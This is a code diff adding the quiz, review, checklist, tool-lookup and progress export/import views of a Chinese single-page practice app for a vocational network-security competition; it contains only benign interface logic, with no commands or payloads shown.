+      h += '<button type="button" class="btn btn-danger-outline mt2" data-act="tiku-wrong" data-task="' + task.id + '">重练本任务错题（' + wrongKeys.length + ' 关）</button>';
+    }
+    h += '</div>';
+  });
+  h += '</div>';
+
+  h += '<button type="button" class="entry entry-solid mt3" data-act="scenario"><b>实操情景演练 · ' + DATA.scenarios.length + ' 题 →</b>'
+     + '<span>给现场、问下一步：应急响应、取证、加固、网络排错，全是实操判断题'
+     + (lastRun ? ' · 上次成绩 ' + lastRun.correct + '/' + lastRun.total : ' · 还没练过') + '</span></button>';
+  h += '<button type="button" class="entry entry-outline mt3" data-act="checklist"><b>历代题型备赛清单 →</b>'
+     + '<span>按太原 2025 / 新疆 2024 / 全国职业院校真题拆的实操清单，已练 ' + store.checklist.length + '/' + checklistTotal + ' 项，勾选存在本机浏览器</span></button>';
+  h += '<button type="button" class="entry entry-outline mt3" data-act="tools"><b>工具速查 · 随身命令手册 →</b>'
+     + '<span>按任务一事件响应 / 任务二数字取证 / 任务三 CTF 分组，每条给用途和可直接抄的命令，支持搜索、点一下复制</span></button>';
+
+  h += '<h2 class="sec">按方向练</h2><p class="sm dim mt1">和队友分工的方向对着练：Web / 渗透归你，加固、取证、网络别落下。</p>';
+  h += '<div class="stack mt4">';
+  DATA.categories.forEach(function(cat){
+    var qs = DATA.bank.filter(function(q){ return q.category === cat; });
+    var mastered = qs.filter(function(q){ return stats.masteredKeys.indexOf(q.qkey) >= 0; }).length;
+    var att = 0, ok = 0;
+    qs.forEach(function(q){
+      var a = store.bank.attempts[q.qkey];
+      if(a){ att += a.n; ok += a.ok; }
+    });
+    var pct = qs.length ? Math.round(mastered / qs.length * 100) : 0;
+    h += '<div class="card"><div class="row-between"><h3 style="margin:0;font-size:1.125rem">' + esc(cat) + '</h3>'
+       + '<span class="term sm dim">已掌握 ' + mastered + '/' + qs.length
+       + (att ? ' · 正确率 ' + Math.round(ok / att * 100) + '%' : '') + '</span></div>'
+       + progressBar(pct, cat + " 掌握进度")
+       + '<button type="button" class="btn btn-outline mt3" data-act="category" data-cat="' + esc(cat) + '">练' + esc(cat) + '（' + qs.length + ' 题）</button></div>';
+  });
+  h += '</div>';
+
+  h += '<div class="mt8">';
+  if(confirmReset){
+    h += '<p class="sm lh">确定清空？基础题、情景题、参考题库的答题记录和错题本一起清，收藏和清单勾选保留。</p>'
+       + '<div class="grid2"><button type="button" class="btn btn-danger" data-act="reset-yes">确定清空</button>'
+       + '<button type="button" class="btn btn-plain" data-act="reset-no">取消</button></div>';
+  }else{
+    h += '<button type="button" class="linkish" data-act="reset" ' + (stats.total === 0 && tkStats.total === 0 ? 'disabled style="opacity:.4"' : '') + '>清空答题记录（错题本一起清，收藏保留）</button>';
+  }
+  h += '<div class="grid2 mt2">'
+     + '<button type="button" class="btn btn-plain sm" data-act="export">导出我的进度</button>'
+     + '<button type="button" class="btn btn-plain sm" data-act="import">导入进度备份</button></div>'
+     + '<p class="xs dim lh mt2">导出的是一个 JSON 文件，换手机或清缓存前先存一份；导入会覆盖当前浏览器里的进度。队友想看你的进度，把导出的文件发给他导入即可——但导入后他那份就变成你的，平时各刷各的别乱导。</p>';
+  h += '</div>';
+  return h;
+}
+
+/* ---------- quiz ---------- */
+function quizHtml(){
+  var q = currentQuestion();
+  if(!q) return '<p class="dim" style="padding:2.5rem 0;text-align:center">题目不见了，回首页重新开始。</p>'
+    + '<button type="button" class="btn btn-primary" data-act="home">回首页</button>';
+  var isLast = session.idx + 1 >= session.keys.length;
+  var bookmarked = session.kind === "bank" && store.bank.bookmarks.indexOf(q.qkey) >= 0;
+  var h = '<div class="topbar">'
+    + '<button type="button" class="back" data-act="home" aria-label="退出本组练习">← 退出</button>'
+    + '<span class="term sm dim">' + esc(session.title) + ' · ' + (session.idx + 1) + '/' + session.keys.length + '</span>';
+  if(session.kind === "bank"){
+    h += '<button type="button" class="accent" style="font-weight:600;padding:0 .5rem" data-act="bookmark" aria-label="' + (bookmarked ? "取消收藏本题" : "收藏本题") + '">' + (bookmarked ? "已收藏" : "收藏") + '</button>';
+  }else{
+    h += '<span class="spacer"></span>';
+  }
+  h += '</div>';
+  h += '<div class="bar mt2" role="progressbar" aria-valuenow="' + (session.idx + 1) + '" aria-valuemin="1" aria-valuemax="' + session.keys.length + '" aria-label="本组进度"><i style="width:' + ((session.idx + 1) / session.keys.length * 100) + '%"></i></div>';
+
+  h += '<div class="mt5" style="display:flex;flex-wrap:wrap;gap:.5rem;align-items:center">';
+  if(session.kind === "bank"){
+    h += '<span class="tag tag-hot">' + esc(q.category) + '</span>';
+  }else{
+    h += '<span class="tag tag-hot">' + esc(session.kind === "tiku" ? q.level : q.topic) + '</span>';
+  }
+  h += '<span class="tag">' + qtypeLabel(q.qtype) + '</span>';
+  if(session.kind === "tiku" && q.scoring) h += '<span class="tag">评分：' + esc(q.scoring) + '</span>';
+  h += '</div>';
+
+  if(session.kind !== "bank"){
+    h += '<div class="scene"><span class="term xs accent" style="font-weight:700">现场</span><p>' + esc(q.scene) + '</p>';
+    if(session.kind === "tiku" && q.submitFormat){
+      h += '<p class="term sm dim"><span class="accent" style="font-weight:700">提交格式：</span>' + esc(q.submitFormat) + '</p>';
+    }
+    h += '</div>';
+  }
+
+  h += '<h2 class="stem">' + esc(q.stem) + '</h2><div class="stack mt5">';
+  q.options.forEach(function(opt, idx){
+    var cls = "opt";
+    if(!session.revealed){
+      if(session.selected.indexOf(idx) >= 0) cls += " sel";
+    }else if(q.answer.indexOf(idx) >= 0) cls += " right";
+    else if(session.selected.indexOf(idx) >= 0) cls += " wrong";
+    else cls += " faded";
+    h += '<button type="button" class="' + cls + '" data-act="choose" data-idx="' + idx + '" aria-label="选项 ' + LETTERS[idx] + '：' + esc(opt) + '">'
+       + '<span class="letter">' + LETTERS[idx] + '</span><span>' + esc(opt) + '</span>';
+    if(session.revealed && q.answer.indexOf(idx) >= 0) h += '<span class="mark accent">✓</span>';
+    if(session.revealed && session.selected.indexOf(idx) >= 0 && q.answer.indexOf(idx) < 0) h += '<span class="mark danger">✗</span>';
+    h += '</button>';
+  });
+  h += '</div>';
+
+  if(q.qtype === "multi" && !session.revealed){
+    h += '<button type="button" class="btn btn-primary mt5" style="font-size:1.125rem" data-act="submit-multi" '
+       + (session.selected.length === 0 ? 'disabled' : '') + '>提交答案</button>';
+  }
+
+  if(session.revealed){
+    var okWord = session.kind === "bank" ? "答对了" : "判断对了";
+    var badWord = session.kind === "bank" ? "答错了" : "判断错了";
+    h += '<p class="verdict ' + (session.lastCorrect ? "accent" : "danger") + '">'
+       + (session.lastCorrect ? "✓ " + okWord : "✗ " + badWord + "，正确答案：" + q.answer.map(function(i){ return LETTERS[i]; }).join("、"))
+       + '</p><div class="explain"><p>' + esc(q.explanation) + '</p>';
+    if(session.kind !== "bank"){
+      h += '<p class="sm"><span class="term accent" style="font-weight:700">可直接背：</span>' + esc(q.keyPoints) + '</p>'
+         + '<p class="sm dim">' + esc(q.trap) + '</p>';
+    }
+    h += '<p class="src">' + esc(q.source) + '</p></div>';
+    h += '<button type="button" class="btn btn-primary mt4" style="font-size:1.125rem" data-act="next">' + (isLast ? "看本组成绩" : "下一题 →") + '</button>';
+  }
+  return h;
+}
+
+/* ---------- summary ---------- */
+function summaryHtml(){
+  var h = '<div style="padding-top:2rem"><p class="term sm dim" style="margin:0">' + esc(session.title) + ' · 完成</p>'
+    + '<p class="score">' + session.right + '<small> / ' + session.keys.length + ' 对</small></p>';
+  if(session.kind === "bank"){
+    h += '<p class="dim lh mt3">' + (session.wrong === 0 ? "全对，这组稳了。"
+      : "错了 " + session.wrong + " 道，已经自动收进错题本，趁热重练一遍记得最牢。") + '</p>';
+  }else{
+    h += '<p class="dim lh mt3">' + (session.wrong === 0 ? "全对，这一组的关卡打法稳了。"
+      : "错了 " + session.wrong + " 道，下面把错题的正确流程、提交格式和易错点再过一遍，这类题比赛里就是照着流程送分/丢分。") + '</p>';
+    var note = session.kind === "tiku" ? DATA.tikuNote
+      : "⚠ " + DATA.scenarioNote;
+    h += '<p class="note mt3" role="note">' + esc(note) + '</p>';
+    if(session.wrongKeys.length){
+      h += '<h3 class="term mt6" style="font-size:1rem">错题回顾（' + session.wrongKeys.length + ' 道）</h3><div class="stack mt3">';
+      session.wrongKeys.forEach(function(k){
+        var q = session.kind === "tiku" ? tkByKey[k] : scByKey[k];
+        if(!q) return;
+        h += '<article class="card"><p class="term xs accent" style="font-weight:700;margin:0">'
+           + esc(session.kind === "tiku" ? q.level : q.topic) + ' · ' + (q.qtype === "multi" ? "多选" : "单选") + '</p>'
+           + '<p class="sm dim lh mt2">' + esc(q.scene) + '</p>'
+           + '<h4 class="lh mt2" style="margin-bottom:0">' + esc(q.stem) + '</h4>'
+           + '<p class="sm mt2">正确答案：<span class="accent" style="font-weight:600">' + esc(answerText(q)) + '</span></p>'
+           + '<p class="sm dim lh mt2">' + esc(q.explanation) + '</p>'
+           + '<p class="sm lh mt2"><span class="term accent" style="font-weight:700">可直接背：</span>' + esc(q.keyPoints) + '</p>'
+           + '<p class="sm dim lh mt2">' + esc(q.trap) + '</p>';
+        if(session.kind === "tiku" && q.submitFormat){
+          h += '<p class="term sm dim lh mt2"><span class="accent" style="font-weight:700">提交格式：</span>' + esc(q.submitFormat) + '</p>';
+        }
+        h += '</article>';
+      });
+      h += '</div>';
+    }
+  }
+  h += '<div class="stack mt8">';
+  if(session.wrongKeys.length){
+    h += '<button type="button" class="btn btn-danger" style="font-size:1.125rem" data-act="retry-wrong">重练这 ' + session.wrongKeys.length + ' 道错题</button>';
+  }
+  if(session.kind === "bank"){
+    h += '<button type="button" class="btn btn-primary" style="font-size:1.125rem" data-act="random">再来一组随机题</button>';
+  }else if(session.kind === "scenario"){
+    h += '<button type="button" class="btn btn-primary" style="font-size:1.125rem" data-act="scenario">再练一遍 ' + DATA.scenarios.length + ' 题</button>';
+  }else{
+    var task = DATA.tikuTasks.filter(function(t){ return t.id === session.taskId; })[0];
+    h += '<button type="button" class="btn btn-primary" style="font-size:1.125rem" data-act="tiku" data-task="' + session.taskId + '">再练一遍' + esc(task ? task.title.split(" · ")[0] : "本任务") + '</button>';
+  }
+  h += '<button type="button" class="btn btn-plain" data-act="home">回首页</button></div></div>';
+  return h;
+}
+
+/* ---------- wrong / bookmarks ---------- */
+function reviewHtml(kind){
+  var isWrong = kind === "wrong";
+  var keys = isWrong ? bucketStats("bank").wrongKeys : store.bank.bookmarks;
+  var qs = keys.map(function(k){ return bankByKey[k]; }).filter(Boolean);
+  var h = '<div class="topbar"><button type="button" class="back" data-act="home" aria-label="返回首页">← 返回</button>'
+    + '<h2>' + (isWrong ? "错题本" : "我的收藏") + '</h2><span class="spacer"></span></div>';
+  if(qs.length){
+    h += '<button type="button" class="btn btn-primary mt4" style="font-size:1.125rem" data-act="' + (isWrong ? "practice-wrong" : "practice-bookmarks") + '">'
+       + (isWrong ? "开始重练（" + qs.length + " 道）" : "练收藏题（" + qs.length + " 道）") + '</button>';
+  }
+  if(!qs.length){
+    h += '<p class="dim lh" style="text-align:center;margin-top:2rem">'
+       + (isWrong ? "暂时没有错题。答错的题会自动收进来，答对一次就移出去。"
+                  : "还没有收藏的题。刷题时点题目右上角的「收藏」，难题、易错题攒起来考前过一遍。") + '</p>';
+  }else{
+    h += '<div class="stack mt5">';
+    qs.forEach(function(q){
+      h += '<article class="card"><p class="term xs accent" style="font-weight:700;margin:0">'
+         + esc(q.category) + ' · ' + (q.qtype === "multi" ? "多选" : q.qtype === "judge" ? "判断" : "单选") + '</p>'
+         + '<h3 class="lh mt2" style="margin-bottom:0;font-size:1rem">' + esc(q.stem) + '</h3>'
+         + '<p class="sm mt2">正确答案：<span class="accent" style="font-weight:600">' + esc(answerText(q)) + '</span></p>'
+         + '<p class="sm dim lh mt2">' + esc(q.explanation) + '</p></article>';
+    });
+    h += '</div>';
+  }
+  return h;
+}
+
+/* ---------- checklist ---------- */
+function checklistHtml(){
+  var total = DATA.checklistGroups.reduce(function(n,g){ return n + g.items.length; }, 0);
+  var done = store.checklist.length;
+  var pct = total ? Math.round(done / total * 100) : 0;
+  var h = '<div class="topbar"><button type="button" class="back" data-act="home" aria-label="返回首页">← 返回</button>'
+    + '<h2>历代题型备赛清单</h2><span class="spacer"></span></div>';
+  h += '<div class="card mt4"><div class="row-between">'
+     + '<p class="term" style="font-size:1.5rem;font-weight:700;margin:0">' + done + '<span class="sm dim" style="font-weight:500"> / ' + total + ' 项已练</span></p>'
+     + '<span class="term sm dim">' + pct + '%</span></div>'
+     + progressBar(pct, "清单完成进度")
+     + '<p class="sm dim lh mt3" style="margin-bottom:0">练完一项、能通过它的自测标准再勾掉，勾选存在这台手机的浏览器里。顺序建议：先模块二应急与取证，再模块一加固，最后模块三 CTF。</p></div>';
+  h += '<p class="note mt4" role="note">⚠ 权重说明：下面各模块分数来自太原 2025、新疆 2024 等外地/历届文件，仅作备赛参考。安徽第十一届正式技术文件尚未公布，权重待正式文件核实，不是安徽已确认规则。</p>';
+  DATA.checklistGroups.forEach(function(g){
+    var gDone = g.items.filter(function(i){ return store.checklist.indexOf(i.key) >= 0; }).length;
+    h += '<div class="mt6"><h3 class="term" style="font-size:1rem;margin:0">' + esc(g.title) + '</h3>'
+       + '<p class="xs dim mt1" style="margin-bottom:0">' + esc(g.weightNote) + ' · 已练 ' + gDone + '/' + g.items.length + '</p>'
+       + '<p class="xs dim mt1" style="margin-bottom:0">' + esc(g.sourceLabel) + '</p><div class="stack mt3">';
+    g.items.forEach(function(item){
+      var checked = store.checklist.indexOf(item.key) >= 0;
+      h += '<article class="card check-item' + (checked ? " done" : "") + '">'
+         + '<label><input type="checkbox" data-check="' + esc(item.key) + '"' + (checked ? " checked" : "")
+         + ' aria-label="标记「' + esc(item.title) + '」为已练完" />'
+         + '<span class="t">' + esc(item.title)
+         + (checked ? '<span class="sm accent" style="font-weight:600;text-decoration:none"> 已练 ✓</span>' : '')
+         + '</span></label>'
+         + '<p class="sm lh mt3"><span class="term accent" style="font-weight:700">练什么：</span>' + esc(item.practice) + '</p>'
+         + '<p class="sm dim lh mt2"><span class="term" style="font-weight:700">怎么自测：</span>' + esc(item.selfTest) + '</p></article>';
+    });
+    h += '</div></div>';
+  });
+  h += '<div class="mt8"><h3 class="term" style="font-size:1rem">清单来源</h3><div class="stack mt3">';
+  DATA.checklistSources.forEach(function(s){
+    h += '<div class="card"><a href="' + esc(s.url) + '" target="_blank" rel="noreferrer" class="sm" style="font-weight:600;text-underline-offset:4px">' + esc(s.label) + '</a>'
+       + '<p class="sm dim lh mt1" style="margin-bottom:0">' + esc(s.detail) + '</p></div>';
+  });
+  h += '</div><p class="xs dim lh mt3">安徽历届原题与保密模块未公开，以上为公开渠道可查的历届/同类赛项文件与真题结构拆解。</p></div>';
+  return h;
+}
+
+/* ---------- tools ---------- */
+function toolMatches(item, q){
+  if(!q) return true;
+  return item.name.toLowerCase().indexOf(q) >= 0
+      || item.use.toLowerCase().indexOf(q) >= 0
+      || item.commands.some(function(c){ return c.toLowerCase().indexOf(q) >= 0; })
+      || (item.tip || "").toLowerCase().indexOf(q) >= 0;
+}
+function toolsListHtml(){
+  var q = toolQuery.trim().toLowerCase();
+  var totalShown = 0;
+  DATA.tools.forEach(function(g){ g.items.forEach(function(i){ if(toolMatches(i,q)) totalShown++; }); });
+  var h = "";
+  if(q) h += '<p class="sm dim mt2" role="status">找到 ' + totalShown + ' 条' + (totalShown === 0 ? '，换个关键词试试，比如工具名或「后门」' : '') + '</p>';
+  if(copiedCmd) h += '<p class="term sm accent mt2" role="status" style="background:var(--ok-bg);border-radius:var(--radius);padding:.5rem .75rem;word-break:break-all">已复制：' + esc(copiedCmd) + '</p>';
+  DATA.tools.forEach(function(group){
+    var items = group.items.filter(function(i){ return toolMatches(i,q); });
+    if(q && !items.length) return;
+    var isOpen = q ? true : toolOpen[group.id] !== false;
+    h += '<div class="mt6"><button type="button" class="group-head" data-act="tool-group" data-group="' + group.id + '" aria-expanded="' + isOpen + '" aria-label="' + (isOpen ? "折叠" : "展开") + esc(group.title) + '">'
+       + '<span><span class="term" style="display:block;font-weight:700">' + esc(group.title) + '</span>'
+       + '<span class="sm dim" style="display:block;margin-top:.25rem;line-height:1.6">' + esc(group.subtitle) + '</span></span>'
+       + '<span class="term sm accent" style="flex-shrink:0">' + items.length + ' 条 ' + (isOpen ? "▾" : "▸") + '</span></button>';
+    if(isOpen){
+      h += '<div class="stack mt3">';
+      items.forEach(function(item){
+        h += '<article class="card"><h3 class="lh" style="margin:0;font-size:1rem">' + esc(item.name) + '</h3>'
+           + '<p class="sm dim lh mt1">' + esc(item.use) + '</p><div class="stack mt3" style="gap:.5rem">';
+        item.commands.forEach(function(cmd){
+          h += '<div class="cmd"><code>' + esc(cmd) + '</code>'
+             + '<button type="button" data-act="copy" data-cmd="' + esc(cmd) + '" aria-label="复制命令：' + esc(cmd) + '">'
+             + (copiedCmd === cmd ? "已复制 ✓" : "复制") + '</button></div>';
+        });
+        h += '</div>';
+        if(item.tip) h += '<p class="sm lh mt3" style="margin-bottom:0"><span class="term accent" style="font-weight:700">要点：</span>' + esc(item.tip) + '</p>';
+        h += '</article>';
+      });
+      h += '</div>';
+    }
+    h += '</div>';
+  });
+  return h;
+}
+function toolsHtml(){
+  return '<div class="topbar"><button type="button" class="back" data-act="home" aria-label="返回首页">← 返回</button>'
+    + '<h2>工具速查</h2><span class="spacer"></span></div>'
+    + '<p class="note mt4" role="note">⚠ 环境参考：以下按参考题库规程的环境整理——Kali 2021 以上攻击机、Ubuntu 22.04 / CentOS 8 / Windows 7·Server 2016 靶机，Wireshark 3.6 以上，另有 VMware、Chrome、VNC、WPS。第十一届安徽省职业技能大赛以正式技术文件为准，命令本身到哪都通用。命令里的 <span class="term" style="color:var(--text)">&lt;尖括号&gt;</span> 换成题目给的实际值再敲。</p>'
+    + '<label style="display:block" class="mt4"><span class="sm" style="font-weight:600">搜索工具或命令</span>'
+    + '<input type="search" class="search" id="tool-search" value="' + esc(toolQuery) + '" placeholder="比如 volatility、后门、sqlmap、SUID…" aria-label="搜索工具或命令" /></label>'
+    + '<div id="tools-list">' + toolsListHtml() + '</div>'
+    + '<p class="sm dim lh mt8">用法：比赛前按任务一→二→三各过一遍，命令不用背全，记住「出什么事敲什么」就行；真到赛场想不起来，先敲工具名加 --help。</p>';
+}
+
+/* ---------- render + events ---------- */
+function render(){
+  var app = document.getElementById("app");
+  var h = "";
+  if(notice) h += '<p class="notice" role="status">' + esc(notice) + '</p>';
+  if(view.kind === "home") h += homeHtml();
+  else if(view.kind === "quiz") h += quizHtml();
+  else if(view.kind === "summary") h += summaryHtml();
+  else if(view.kind === "wrong") h += reviewHtml("wrong");
+  else if(view.kind === "bookmarks") h += reviewHtml("bookmarks");
+  else if(view.kind === "checklist") h += checklistHtml();
+  else if(view.kind === "tools") h += toolsHtml();
+  app.innerHTML = h;
+  var search = document.getElementById("tool-search");
+  if(search){
+    search.addEventListener("input", function(){
+      toolQuery = search.value; copiedCmd = "";
+      document.getElementById("tools-list").innerHTML = toolsListHtml();
+    });
+  }
+}
+
+function exportProgress(){
+  var blob = new Blob([JSON.stringify(store, null, 2)], { type:"application/json" });
+  var url = URL.createObjectURL(blob);
+  var a = document.createElement("a");
+  a.href = url; a.download = "网络安全刷题进度.json";
+  document.body.appendChild(a); a.click(); a.remove();
+  setTimeout(function(){ URL.revokeObjectURL(url); }, 1000);
+  notice = "进度已导出成文件，存好。换手机时在新手机打开本页点「导入进度备份」。";
+  render();
+}
+function importProgress(file){
+  var reader = new FileReader();
+  reader.onload = function(){
+    try{
+      var parsed = JSON.parse(String(reader.result));
+      if(!parsed || parsed.v !== 1 || !parsed.bank || !parsed.scenario || !parsed.tiku || !Array.isArray(parsed.checklist)){
+        throw new Error("bad shape");
+      }
+      store = parsed; save();
+      notice = "进度导入成功，已经是备份里的那份了。";
+    }catch(e){
+      notice = "这个文件读不出来，确认选的是之前导出的进度 JSON。";
+    }
+    render();
+  };
+  reader.readAsText(file);
+}
+
+document.addEventListener("click", function(e){
+  var el = e.target.closest ? e.target.closest("[data-act]") : null;
+  if(!el || el.disabled) return;
+  var act = el.getAttribute("data-act");
+  if(act === "home"){ confirmReset = false; go({ kind:"home" }); }
+  else if(act === "random") startRandom();
+  else if(act === "wrong") go({ kind:"wrong" });
+  else if(act === "bookmarks") go({ kind:"bookmarks" });
+  else if(act === "checklist") go({ kind:"checklist" });
+  else if(act === "tools"){ copiedCmd = ""; go({ kind:"tools" }); }
+  else if(act === "scenario") startSession("scenario", "实操情景演练", DATA.scenarios.map(function(q){ return q.qkey; }));
+  else if(act === "tiku") startTiku(el.getAttribute("data-task"));
+  else if(act === "tiku-wrong"){
+    var taskId = el.getAttribute("data-task");
+    var wrong = bucketStats("tiku").wrongKeys.filter(function(k){ return tkByKey[k] && tkByKey[k].task === taskId; });
+    startTiku(taskId, shuffle(wrong));
+  }
+  else if(act === "category"){
+    var cat = el.getAttribute("data-cat");
+    startSession("bank", cat + " · 专项练习",
+      shuffle(DATA.bank.filter(function(q){ return q.category === cat; }).map(function(q){ return q.qkey; })));
+  }
+  else if(act === "practice-wrong") startSession("bank", "错题重练", shuffle(bucketStats("bank").wrongKeys));
+  else if(act === "practice-bookmarks") startSession("bank", "收藏题练习", shuffle(store.bank.bookmarks));
+  else if(act === "choose") choose(Number(el.getAttribute("data-idx")));
+  else if(act === "submit-multi") reveal(session.selected.slice());
+  else if(act === "next") nextQuestion();
+  else if(act === "retry-wrong") startSession(session.kind, session.title, shuffle(session.wrongKeys), session.taskId);
+  else if(act === "bookmark"){
+    var q = currentQuestion(); if(!q) return;
+    var i = store.bank.bookmarks.indexOf(q.qkey);
+    if(i >= 0) store.bank.bookmarks.splice(i,1); else store.bank.bookmarks.push(q.qkey);
+    save(); render();
+  }
+  else if(act === "reset"){ confirmReset = true; render(); }
+  else if(act === "reset-no"){ confirmReset = false; render(); }
+  else if(act === "reset-yes"){
+    store.bank.attempts = {}; store.scenario.attempts = {}; store.scenario.lastRun = null; store.tiku.attempts = {};
+    save(); confirmReset = false;
+    notice = "答题记录已清空，错题本也一并清了，收藏和清单勾选还在。";
+    render();
+  }
+  else if(act === "export") exportProgress();
+  else if(act === "import"){
+    var input = document.createElement("input");
+    input.type = "file"; input.accept = "application/json,.json";
+    input.addEventListener("change", function(){ if(input.files[0]) importProgress(input.files[0]); });
+    input.click();
+  }
+  else if(act === "tool-group"){
+    var g = el.getAttribute("data-group");
+    toolOpen[g] = toolOpen[g] === false ? true : false;
+    document.getElementById("tools-list").innerHTML = toolsListHtml();
+  }
+  else if(act === "copy"){
+    var cmd = el.getAttribute("data-cmd");
+    var done = function(){ copiedCmd = cmd; document.getElementById("tools-list").innerHTML = toolsListHtml(); };
+    if(navigator.clipboard && navigator.clipboard.writeText){
+      navigator.clipboard.writeText(cmd).then(done, function(){ fallbackCopy(cmd, done); });
+    }else fallbackCopy(cmd, done);
+  }
+});
+function fallbackCopy(text, done){
+  var ta = document.createElement("textarea");
+  ta.value = text; ta.style.position = "fixed"; ta.style.opacity = "0";
+  document.body.appendChild(ta); ta.select();
+  try{ document.execCommand("copy"); done(); }catch(e){ /* leave list unchanged */ }
+  ta.remove();
+}
+document.addEventListener("change", function(e){
+  var key = e.target.getAttribute && e.target.getAttribute("data-check");
+  if(!key) return;
+  var i = store.checklist.indexOf(key);
+  if(e.target.checked && i < 0) store.checklist.push(key);
+  if(!e.target.checked && i >= 0) store.checklist.splice(i,1);
+  save(); render();
+});
+
+render();
+</script>
+</body>
+</html>
